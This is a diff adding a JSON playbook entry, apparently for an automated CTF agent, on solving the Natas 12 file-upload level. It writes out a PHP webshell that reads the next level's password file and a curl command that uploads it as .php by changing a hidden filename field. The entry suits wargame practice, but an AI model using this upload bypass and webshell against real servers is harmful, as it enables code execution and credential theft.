@@ -1,0 +1,32 @@
+{
+  "id": "web-natas-upload-hidden-filename",
+  "category": "web-upload",
+  "title": "Natas 上传：改隐藏 filename 的扩展名为 .php，上传后访问拿下一关口令",
+  "tags": [
+    "web",
+    "natas",
+    "upload",
+    "文件上传",
+    "filename",
+    "php",
+    "multipart"
+  ],
+  "triggers": [
+    "natas12",
+    "name=[\"']?uploadedfile",
+    "choose a jpeg",
+    "makerandompathfromfilename",
+    "multipart/form-data",
+    "move_uploaded_file"
+  ],
+  "skill": "file-upload",
+  "budget": 4,
+  "playbook": [
+    "隐藏字段 filename 决定 upload/ 下的扩展名：先用 run_command 写 payload：printf '%s' '<?php echo file_get_contents(\"/etc/natas_webpass/natas<N+1>\"); ?>' > /work/shell.php（N=当前关卡号，如 natas12 → natas13）",
+    "curl -u natas12:<password> -F 'filename=shell.php' -F 'uploadedfile=@/work/shell.php' http://<host>/index.php；不要用 http_request 手搓 multipart（boundary 不匹配会让 PHP 收不到 $_FILES）。响应必须含 has been uploaded；若仍只是表单（约 1224B）说明没上传成功",
+    "解析响应里的 upload/<随机>.php 并 GET（不要猜 shell.php）；输出即下一关口令；.php 不解析再试 .php5/.phtml"
+  ],
+  "lesson": "上传点的扩展名若来自客户端隐藏字段，就可以直接改成 .php；上传后用响应给出的 upload/<随机>.php 路径访问执行，读取 /etc/natas_webpass/natas<N+1>。",
+  "applicability": "授权 CTF/Natas 中出现 multipart 上传表单、隐藏 filename 字段时使用。",
+  "status": "curated"
+}
